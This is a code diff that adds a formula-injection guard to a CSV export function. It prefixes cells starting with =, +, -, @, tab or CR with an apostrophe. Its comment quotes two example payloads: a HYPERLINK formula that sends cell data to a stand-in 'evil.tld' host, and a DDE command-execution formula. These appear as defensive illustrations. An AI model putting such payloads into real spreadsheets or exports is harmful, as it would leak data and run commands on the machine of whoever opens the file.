@@ -12,7 +12,19 @@ export const dynamic = "force-dynamic"
 
 function csvCell(v: string | null) {
   const s = v ?? ""
-  return /[",\n]/.test(s) ? `"${s.replace(/"/g, '""')}"` : s
+  // Formula injection guard. `college` and `source` arrive from POST
+  // /api/waitlist, which is public and unauthenticated — anyone can put
+  // `=HYPERLINK("https://evil.tld/?x="&A1,"Click")` or a `=cmd|'/c calc'!A1`
+  // DDE payload in there. RFC-4180 quoting alone does not stop it: Excel and
+  // Sheets evaluate a cell that *starts* with = + - @ (or tab/CR) regardless
+  // of quoting, and it would evaluate in the session of whoever opens the
+  // export — an admin, holding the rest of the waitlist's PII.
+  //
+  // Prefixing an apostrophe forces the cell to text. It is visible in the
+  // spreadsheet, which is the correct tradeoff: an admin seeing '=... knows
+  // someone tried something.
+  const guarded = /^[=+\-@\t\r]/.test(s) ? `'${s}` : s
+  return /[",\n]/.test(guarded) ? `"${guarded.replace(/"/g, '""')}"` : guarded
 }
 
 export async function GET(req: Request) {
